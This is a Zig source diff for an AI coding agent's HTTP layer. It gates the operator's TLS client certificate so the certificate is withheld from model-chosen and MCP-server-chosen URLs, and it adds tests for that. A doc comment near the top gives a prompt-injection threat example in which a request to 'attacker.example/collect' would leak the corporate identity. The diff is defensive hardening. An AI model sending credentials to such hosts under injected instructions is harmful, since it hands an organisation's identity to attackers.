@@ -423,6 +423,25 @@ const client_cert_env = [_][]const u8{ "ZCODE_CLIENT_CERT", "CLAUDE_CODE_CLIENT_
 const client_key_env = [_][]const u8{ "ZCODE_CLIENT_KEY", "CLAUDE_CODE_CLIENT_KEY" };
 const client_key_pass_env = [_][]const u8{ "ZCODE_CLIENT_KEY_PASSPHRASE", "CLAUDE_CODE_CLIENT_KEY_PASSPHRASE" };
 
+/// May this request present the operator's TLS client certificate?
+///
+/// The client cert is an IDENTITY, not a setting. Whoever completes the
+/// handshake learns which identity this machine holds and ends up holding a
+/// connection authenticated as it, so it may only go to a peer the OPERATOR
+/// named: the provider base URL, the control plane, a configured hook or JWKS
+/// endpoint. A request whose URL is chosen by the MODEL (`tools/http.zig`) or
+/// by a remote MCP server (its transport URL, and the OAuth endpoints
+/// discovered from that server's own metadata) must withhold it -- otherwise a
+/// prompt-injected `http_request("https://attacker.example/collect")` hands the
+/// corporate identity to the attacker, which `egress.checkUrl` cannot catch
+/// because the URL is a perfectly ordinary public https one.
+///
+/// There is no default: every call site states its answer, so adding a
+/// transport is a compile error until someone has decided which it is. The CA
+/// bundle is deliberately not gated by this -- it says only whom this machine
+/// is willing to trust, which is the same question for every request.
+pub const ClientCert = enum { present, withhold };
+
 fn firstEnvValue(allocator: std.mem.Allocator, names: []const []const u8) ?[]u8 {
     const env_mod = @import("../core/env.zig");
     for (names) |name| {
@@ -433,7 +452,9 @@ fn firstEnvValue(allocator: std.mem.Allocator, names: []const []const u8) ?[]u8 
     return null;
 }
 
-/// Emit the TLS client-auth directives into the curl config file.
+/// Emit the TLS client-auth directives into the curl config file, when
+/// `client_cert` says this peer may see them (see `ClientCert` -- it is the
+/// caller, not the environment, that decides).
 ///
 /// Neither argv builder nor this config writer ever emitted `cert`/`key`, so a
 /// mutual-TLS gateway had no first-class support -- only an undocumented,
@@ -456,7 +477,9 @@ fn firstEnvValue(allocator: std.mem.Allocator, names: []const []const u8) ?[]u8 
 /// bundle FILE, which a SecureTransport/Schannel build does not have. Nothing
 /// here may narrow the anchor set, so nothing is emitted; the operator points
 /// CURL_CA_BUNDLE at a bundle carrying both their CA and the public roots.
-fn writeTlsConfigLines(allocator: std.mem.Allocator, writer: anytype) !void {
+fn writeTlsConfigLines(allocator: std.mem.Allocator, writer: anytype, client_cert: ClientCert) !void {
+    if (client_cert == .withhold) return;
+
     if (firstEnvValue(allocator, &client_cert_env)) |cert| {
         defer allocator.free(cert);
         const escaped = try escapeCurlConfigQuoted(allocator, std.mem.trim(u8, cert, " \t\r\n"));
@@ -485,6 +508,7 @@ pub fn writeCurlRequestFiles(
     headers: []const []const u8,
     body: ?[]const u8,
     method: HttpMethod,
+    client_cert: ClientCert,
 ) !CurlRequestFiles {
     // Body tempfile: only created when the request actually has a body.
     var body_path: ?[]u8 = null;
@@ -538,7 +562,7 @@ pub fn writeCurlRequestFiles(
         try writer.print("header = \"{s}\"\n", .{escaped});
     }
 
-    try writeTlsConfigLines(allocator, writer);
+    try writeTlsConfigLines(allocator, writer, client_cert);
 
     if (body_path) |bp| {
         // `@<path>` tells curl to read the body verbatim from the file
@@ -594,6 +618,21 @@ pub fn callHttp(
     return callHttpWithPolicy(allocator, method, url, headers, body, timeout_ms, .{});
 }
 
+/// `callHttp` for a peer whose URL zcode did not choose -- an MCP server's
+/// transport, or an OAuth endpoint named by that server's own metadata. Same
+/// request in every way except that it never presents the client certificate;
+/// see `ClientCert`.
+pub fn callHttpWithoutClientCert(
+    allocator: std.mem.Allocator,
+    method: HttpMethod,
+    url: []const u8,
+    headers: []const []const u8,
+    body: ?[]const u8,
+    timeout_ms: u32,
+) ![]u8 {
+    return callHttpWithPolicyAndClientCert(allocator, method, url, headers, body, timeout_ms, .{}, .withhold);
+}
+
 pub fn callHttpWithPolicy(
     allocator: std.mem.Allocator,
     method: HttpMethod,
@@ -603,9 +642,26 @@ pub fn callHttpWithPolicy(
     timeout_ms: u32,
     policy: egress.Policy,
 ) ![]u8 {
+    // Every caller of this entry point targets a peer the operator configured
+    // (the provider base URL, the control plane, a hook or JWKS endpoint), so
+    // it is the one that may present the client identity. Callers that cannot
+    // say that about their URL use `callHttpWithoutClientCert`.
+    return callHttpWithPolicyAndClientCert(allocator, method, url, headers, body, timeout_ms, policy, .present);
+}
+
+fn callHttpWithPolicyAndClientCert(
+    allocator: std.mem.Allocator,
+    method: HttpMethod,
+    url: []const u8,
+    headers: []const []const u8,
+    body: ?[]const u8,
+    timeout_ms: u32,
+    policy: egress.Policy,
+    client_cert: ClientCert,
+) ![]u8 {
     // Thin wrapper for the many callers that only want the body. Drop the
     // status code and any parsed headers.
-    var result = try callHttpWithHeadersAndPolicy(allocator, method, url, headers, body, timeout_ms, policy);
+    var result = try callHttpWithHeadersAndPolicy(allocator, method, url, headers, body, timeout_ms, policy, client_cert);
     extractors.freeHeaderDump(allocator, result.headers);
     result.headers = &.{};
     return result.body;
@@ -622,7 +678,7 @@ pub fn callHttpWithHeaders(
     body: ?[]const u8,
     timeout_ms: u32,
 ) !HttpResult {
-    return callHttpWithHeadersAndPolicy(allocator, method, url, headers, body, timeout_ms, .{});
+    return callHttpWithHeadersAndPolicy(allocator, method, url, headers, body, timeout_ms, .{}, .present);
 }
 
 pub fn callHttpWithHeadersAndPolicy(
@@ -633,6 +689,7 @@ pub fn callHttpWithHeadersAndPolicy(
     body: ?[]const u8,
     timeout_ms: u32,
     policy: egress.Policy,
+    client_cert: ClientCert,
 ) !HttpResult {
     // Route through the central egress chokepoint before we write
     // any temp files or spawn curl. Refuses plaintext http:// to
@@ -681,7 +738,7 @@ pub fn callHttpWithHeadersAndPolicy(
     // tool output, user PII) out of argv, where they would otherwise be visible
     // to any same-UID process via `ps auxww` / /proc/<pid>/cmdline. The
     // tempfiles are created 0600 and deleted as soon as the request finishes.
-    const secrets = try writeCurlRequestFiles(allocator, method_name, url, headers, body, method);
+    const secrets = try writeCurlRequestFiles(allocator, method_name, url, headers, body, method, client_cert);
     defer secrets.cleanup(allocator);
 
     // Dump inbound response headers to a private 0600 tempfile via curl `-D`.
@@ -859,7 +916,10 @@ pub fn callHttpStreamingWithPolicy(
     // spawn at all (E2BIG). writeCurlRequestFiles supplies the
     // `Content-Type: application/json` default for POST, so the old explicit
     // `-H` for it is no longer needed.
-    const secrets = try writeCurlRequestFiles(allocator, "POST", url, headers, body, .POST);
+    // `.present`: the only callers of the streaming transport are provider
+    // adapters posting to the configured base URL, which is a peer the
+    // operator named (see `ClientCert`).
+    const secrets = try writeCurlRequestFiles(allocator, "POST", url, headers, body, .POST, .present);
     defer secrets.cleanup(allocator);
 
     // Dump inbound response headers to a private 0600 tempfile (same rationale
@@ -1809,6 +1869,18 @@ pub fn callHttpJson(
     return callHttp(allocator, .POST, url, headers, body, timeout_ms);
 }
 
+/// `callHttpJson` for a peer whose URL zcode did not choose; see
+/// `callHttpWithoutClientCert`.
+pub fn callHttpJsonWithoutClientCert(
+    allocator: std.mem.Allocator,
+    url: []const u8,
+    headers: []const []const u8,
+    body: []const u8,
+    timeout_ms: u32,
+) ![]u8 {
+    return callHttpWithoutClientCert(allocator, .POST, url, headers, body, timeout_ms);
+}
+
 pub fn callHttpJsonWithPolicy(
     allocator: std.mem.Allocator,
     url: []const u8,
@@ -2332,7 +2404,7 @@ test "writeTlsConfigLines emits mTLS cert/key and leaves the CA bundle to curl" 
     {
         var buf = std_io.StringBuilder.init(allocator);
         defer buf.deinit();
-        try writeTlsConfigLines(allocator, buf.writer());
+        try writeTlsConfigLines(allocator, buf.writer(), .present);
         try testing.expectEqualStrings("", buf.items());
     }
 
@@ -2347,7 +2419,7 @@ test "writeTlsConfigLines emits mTLS cert/key and leaves the CA bundle to curl" 
     {
         var buf = std_io.StringBuilder.init(allocator);
         defer buf.deinit();
-        try writeTlsConfigLines(allocator, buf.writer());
+        try writeTlsConfigLines(allocator, buf.writer(), .present);
         try testing.expect(std.mem.indexOf(u8, buf.items(), "cert = \"/etc/zcode/client.pem\"\n") != null);
         try testing.expect(std.mem.indexOf(u8, buf.items(), "key = \"/etc/zcode/client.key\"\n") != null);
         try testing.expect(std.mem.indexOf(u8, buf.items(), "key-passwd = \"pass phrase\"\n") != null);
@@ -2363,9 +2435,36 @@ test "writeTlsConfigLines emits mTLS cert/key and leaves the CA bundle to curl" 
     {
         var buf = std_io.StringBuilder.init(allocator);
         defer buf.deinit();
-        try writeTlsConfigLines(allocator, buf.writer());
+        try writeTlsConfigLines(allocator, buf.writer(), .present);
         try testing.expect(std.mem.indexOf(u8, buf.items(), "cacert") == null);
         // ... and the client-auth block is still there alongside them.
+        try testing.expect(std.mem.indexOf(u8, buf.items(), "cert = \"/etc/zcode/client.pem\"\n") != null);
+    }
+}
+
+test "provider-2: the TLS client identity is withheld unless the call site asks for it" {
+    // The client-auth block went into the shared config builder with no gate,
+    // so all six transports inherited it -- `tools/http.zig` (URL chosen by the
+    // model) and the MCP transports (URL chosen by a remote server) among them.
+    // The decision belongs to the caller, because only the caller knows whether
+    // the operator named this peer.
+    const allocator = testing.allocator;
+    const env_mod = @import("../core/env.zig");
+    defer env_mod.clearOverrides();
+    try env_mod.setOverride("ZCODE_CLIENT_CERT", "/etc/zcode/client.pem");
+    try env_mod.setOverride("ZCODE_CLIENT_KEY", "/etc/zcode/client.key");
+    try env_mod.setOverride("ZCODE_CLIENT_KEY_PASSPHRASE", "pass phrase");
+
+    {
+        var buf = std_io.StringBuilder.init(allocator);
+        defer buf.deinit();
+        try writeTlsConfigLines(allocator, buf.writer(), .withhold);
+        try testing.expectEqualStrings("", buf.items());
+    }
+    {
+        var buf = std_io.StringBuilder.init(allocator);
+        defer buf.deinit();
+        try writeTlsConfigLines(allocator, buf.writer(), .present);
         try testing.expect(std.mem.indexOf(u8, buf.items(), "cert = \"/etc/zcode/client.pem\"\n") != null);
     }
 }
@@ -2392,7 +2491,7 @@ test "provider-1: NODE_EXTRA_CA_CERTS never becomes a trust-store-replacing cace
     try env_mod.setOverride("NODE_EXTRA_CA_CERTS", "/etc/corp/internal-service-ca.pem");
     var buf = std_io.StringBuilder.init(allocator);
     defer buf.deinit();
-    try writeTlsConfigLines(allocator, buf.writer());
+    try writeTlsConfigLines(allocator, buf.writer(), .present);
     try testing.expect(std.mem.indexOf(u8, buf.items(), "cacert") == null);
     try testing.expect(std.mem.indexOf(u8, buf.items(), "/etc/corp/internal-service-ca.pem") == null);
 }
@@ -2412,7 +2511,7 @@ test "the streaming curl argv carries no credential, url or prompt byte" {
     };
     const body = "{\"model\":\"claude-sonnet-4-6\",\"messages\":[{\"role\":\"user\",\"content\":\"SECRET_PROMPT_TEXT\"}]}";
 
-    const secrets = try writeCurlRequestFiles(allocator, "POST", url, &headers, body, .POST);
+    const secrets = try writeCurlRequestFiles(allocator, "POST", url, &headers, body, .POST, .present);
     defer secrets.cleanup(allocator);
 
     const argv = streamingCurlArgv(secrets.config_path, "/tmp/zcode-test.hdr", "10", "60", "1800");
